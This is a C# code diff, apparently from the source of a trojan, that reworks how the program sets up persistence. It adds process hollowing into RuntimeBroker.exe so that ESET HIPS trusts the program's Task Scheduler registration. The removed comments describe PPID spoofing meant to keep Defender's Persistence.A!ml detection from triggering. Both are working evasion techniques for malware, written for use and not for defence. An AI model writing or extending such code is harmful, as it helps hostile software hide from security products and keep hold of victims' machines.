@@ -303,19 +303,28 @@ partial class Program
                 // Already at install path — re-acquire mutex.
                 if (Config.UseMutex) ReacquireMutex();
 
-                // Spawn an isolated PPID-spoofed worker (appears as Explorer child) that writes
-                // all persistence registry/task/lnk keys and then exits.
-                // This process has NO network connection → Defender cannot combine persistence
-                // writes with trojan network behavior → Persistence.A!ml does not trigger.
+                // Spawn an isolated persist worker that writes all persistence registry/task/lnk keys.
+                // When hollowing is enabled, run it inside a hollowed trusted process (RuntimeBroker.exe)
+                // so ESET HIPS allows the Task Scheduler RPC call — ESET blocks RegisterTask from
+                // unknown binaries but trusts built-in Windows processes.
                 var persistExe = Persistence.GetInstalledPath(Config.PersistName) ?? Environment.ProcessPath ?? "";
                 if (!string.IsNullOrEmpty(persistExe))
                 {
-                    ProcessHollowing.SpawnDetached(persistExe, new Dictionary<string, string?>
+                    var wEnv = new Dictionary<string, string?>
                     {
-                        ["SERO_PERSIST_WORKER"]            = "1",
-                        [ProcessHollowing.HOLLOW_ENV_KEY]  = null,
-                        ["SERO_GUARDIAN"]                  = null,
-                    });
+                        ["SERO_PERSIST_WORKER"]           = "1",
+                        [ProcessHollowing.HOLLOW_ENV_KEY] = null,
+                        ["SERO_GUARDIAN"]                 = null,
+                    };
+                    bool spawned = false;
+                    if (Config.EnableHollowing)
+                    {
+                        int pid = ProcessHollowing.Hollow(persistExe, Config.HollowTarget,
+                            skipPpidSpoof: admin, envOverrides: wEnv);
+                        spawned = pid > 0;
+                    }
+                    if (!spawned)
+                        ProcessHollowing.SpawnDetached(persistExe, wEnv);
                 }
 
                 // HKLM Run write is handled entirely by the SERO_PERSIST_WORKER so the
